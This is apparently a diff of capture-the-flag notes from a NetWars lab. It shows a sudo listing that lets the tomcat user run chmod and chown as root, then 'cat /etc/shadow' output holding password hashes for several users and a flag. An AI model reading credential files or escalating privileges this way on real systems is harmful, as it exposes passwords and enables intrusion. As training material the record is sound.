@@ -177,3 +177,34 @@ Matching Defaults entries for tomcat on c3cf8ea958d7:
 
 User tomcat may run the following commands on c3cf8ea958d7:
     (root) NOPASSWD: /bin/chmod, /bin/chown, /bin/chgrp
+
+
+***
+
+cat /etc/shadow
+root:$1$MSizuWec$HYoBof/D0uPC/hJ6VgleS0:0:99999:7::NetWars{ShadowSuccess}:
+daemon:*:18198:0:99999:7:::
+bin:*:18198:0:99999:7:::
+sys:*:18198:0:99999:7:::
+sync:*:18198:0:99999:7:::
+games:*:18198:0:99999:7:::
+man:*:18198:0:99999:7:::
+lp:*:18198:0:99999:7:::
+mail:*:18198:0:99999:7:::
+news:*:18198:0:99999:7:::
+uucp:*:18198:0:99999:7:::
+proxy:*:18198:0:99999:7:::
+www-data:*:18198:0:99999:7:::
+backup:*:18198:0:99999:7:::
+list:*:18198:0:99999:7:::
+irc:*:18198:0:99999:7:::
+gnats:*:18198:0:99999:7:::
+sshd:*:18198:0:99999:7:::
+nobody:*:18198:0:99999:7:::
+_apt:*:18198:0:99999:7:::
+messagebus:*:18206:0:99999:7:::
+tomcat:$1$E7pgiceU$cttdPDI5AkzsQN5nfDCF.1:18206:0:99999:7:::
+jorestes:$1$yMOrG0sS$Zvu186yAgemOr9dD/bjQn1:18204:0:99999:7:::
+pemma:$1$xILuqV5/$p5IpFlNopnhlkGC/ElSXR0:18204:0:99999:7:::
+cghislaine:$1$xILuqV5/$p5IpFlNopnhlkGC/ElSXR0:18204:0:99999:7:::
+asayaka:$1$NdTXicah$q8l7OLDBc11QqRX9NTbrc0:18204:0:99999:7:::
